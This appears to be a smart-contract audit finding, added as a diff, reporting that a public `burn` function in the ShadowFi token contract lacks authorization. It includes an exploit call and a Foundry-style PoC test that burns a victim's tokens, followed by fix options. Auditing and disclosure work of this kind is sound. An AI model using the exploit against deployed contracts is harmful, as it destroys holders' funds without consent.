@@ -1,0 +1,65 @@
+I found **1 concrete access-control vulnerability** (present in both files, since they are duplicates).
+
+---
+
+### 1) `burn(address account, uint256 _amount)` — **missing authorization**
+
+- **Location:** `MainContractFlattened.sol` and `ShadowFi.sol`, in the **Added Functions** section near the end (function `burn`, approx. lines `~860-865` depending on banner/comments).
+- **Vulnerable code:**
+  ```solidity
+  function burn(address account, uint256 _amount) public {
+      _transferFrom(account, DEAD, _amount);
+      emit burnTokens(account, _amount);
+  }
+  ```
+
+#### Why this is an access-control issue
+`burn` is `public` and has **no** `onlyOwner` / `authorizedFor(...)` / allowance check tied to `account`.
+
+Any external caller can force-transfer tokens from **any holder** to the dead address via `_transferFrom(account, DEAD, _amount)`, i.e. burn other users’ tokens without consent.
+
+Even though `_transferFrom` enforces max tx and blacklist checks, those are not ownership/authorization checks. An attacker can still repeatedly burn victim funds (up to tx limit per call).
+
+---
+
+## Proof of Concept (PoC)
+
+### Scenario
+- `victim` holds tokens.
+- Trading time-lock has passed (`block.timestamp > transferBlockTime`) as in normal live operation.
+- `attacker` is any random EOA, not owner, no allowance from victim.
+
+### Exploit call
+```solidity
+shadowFi.burn(victim, amount);
+```
+
+### Result
+- `victim` balance decreases by `amount`.
+- `DEAD` balance increases by `amount`.
+- No permission or approval from `victim` is required.
+
+### Minimal test-style PoC
+```solidity
+// setup: owner transfers tokens to victim
+vm.prank(owner);
+shadowFi.transfer(victim, 1_000e9);
+
+// attacker burns victim's tokens
+vm.prank(attacker);
+shadowFi.burn(victim, 100e9);
+
+// assert unauthorized state change succeeded
+assertEq(shadowFi.balanceOf(victim), 900e9);
+assertEq(shadowFi.balanceOf(0x000000000000000000000000000000000000dEaD), 100e9);
+```
+
+---
+
+## Recommended fix
+Restrict `burn` to:
+- either `onlyOwner` / `authorizedFor(Permission.…)`, **or**
+- only self-burn (`require(account == msg.sender)`), **or**
+- allowance-based burn (`burnFrom` style using `_allowances[account][msg.sender]`).
+
+Without one of these, this remains a critical unauthorized balance-destruction primitive.
